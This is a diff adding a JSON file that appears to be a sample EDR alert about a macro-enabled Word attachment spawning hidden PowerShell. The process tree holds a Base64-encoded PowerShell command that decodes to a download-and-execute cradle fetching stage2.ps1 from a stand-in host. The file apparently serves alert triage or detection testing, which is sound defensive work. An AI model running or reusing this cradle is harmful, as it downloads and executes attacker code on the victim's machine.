@@ -1,0 +1,35 @@
+{
+  "alert_id": "ALR-1003",
+  "rule_name": "Office application spawned encoded PowerShell",
+  "timestamp": "2026-11-19T09:31:55Z",
+  "source": "edr / process telemetry",
+  "severity_hint": "high",
+  "host": {
+    "hostname": "FIN-WS-042",
+    "ip": "10.10.8.42",
+    "os": "Windows 11 Enterprise"
+  },
+  "user": "CORP\\a.chen",
+  "description": "WINWORD.EXE launched powershell.exe with a hidden window and a Base64-encoded command shortly after a .docm attachment was opened.",
+  "process_tree": [
+    {
+      "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "command_line": "\"WINWORD.EXE\" /n \"C:\\Users\\a.chen\\Downloads\\Q4_Remittance_Advice.docm\"",
+      "file_sha256": "f960f20f179e1958c5b9c8ef907013f9c043c4beb3e06d22c47e516a65ece8f2"
+    },
+    {
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "command_line": "powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGUAeABhAG0AcABsAGUALgBuAGUAdAAvAHMAdABhAGcAZQAyAC4AcABzADEAJwApAA==",
+      "parent_image": "WINWORD.EXE"
+    }
+  ],
+  "network": [
+    {
+      "time": "2026-11-19T09:31:57Z",
+      "dest_domain": "cdn-update.example.net",
+      "dest_ip": "192.0.2.144",
+      "dest_port": 80,
+      "url": "http://cdn-update.example.net/stage2.ps1"
+    }
+  ]
+}
